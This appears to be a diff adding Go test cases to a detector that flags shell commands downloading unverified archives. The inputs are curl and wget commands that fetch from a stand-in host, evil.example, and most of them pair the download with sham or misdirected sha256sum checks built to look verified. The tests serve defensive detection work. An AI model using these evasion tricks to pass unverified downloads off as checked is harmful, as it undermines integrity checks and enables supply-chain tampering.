@@ -255,6 +255,51 @@ func TestInspectDownloadsDefenseInDepthEdgeCases(t *testing.T) {
 			raw:  `bash -oo pipefail errexit -c 'curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip'`,
 			want: []Kind{KindUnverifiedArchive},
 		},
+		{
+			name: "non-canonical /dev//stdin self-check tautology does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && sha256sum /tmp/evil.zip | sha256sum -c /dev//stdin`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "cat /dev/null | sha256sum | sha256sum -c - does NOT verify download",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && cat /dev/null | sha256sum /tmp/evil.zip | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "echo hash | sha256sum | sha256sum -c - intermediate stage discards stdin and does NOT verify",
+			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/evil.zip" | sha256sum /tmp/evil.zip | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "mixed curl -o /tmp/trusted/app.tar.gz and -O same basename still flags unverified CWD download",
+			raw:  `curl -fsSL -o /tmp/trusted/app.tar.gz https://trusted.example/app.tar.gz -O https://evil.example/app.tar.gz && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/trusted/app.tar.gz" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "wget -P DIR -O relfile writes to CWD and is NOT verified by hash for DIR/relfile",
+			raw:  `wget -P /tmp/trusted https://trusted.example/app.tar.gz && wget -P /tmp/trusted -O app.tar.gz https://evil.example/app.tar.gz && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/trusted/app.tar.gz" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "curl --output-dir DIR redirected > relfile writes to CWD and is NOT verified by hash for DIR/relfile",
+			raw:  `curl -fsSL -o /tmp/trusted/app.tar.gz https://trusted.example/app.tar.gz && curl -fsSL --output-dir /tmp/trusted https://evil.example/app.tar.gz > app.tar.gz && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/trusted/app.tar.gz" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "bash -c followed by -O extglob still extracts script",
+			raw:  `bash -c -O extglob 'curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip'`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "bash -c followed by -- still extracts script",
+			raw:  `bash -c -- 'curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip'`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name:   "printf with literal backslash-n verifies single download cleanly without false positive",
+			raw:    `curl -fsSL -o /tmp/ok.zip https://ok.example/ok.zip && printf 'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip\n' | sha256sum -c -`,
+			forbid: []Kind{KindUnverifiedArchive, KindUnverifiedFile},
+		},
 	}
 
 	for _, tc := range cases {
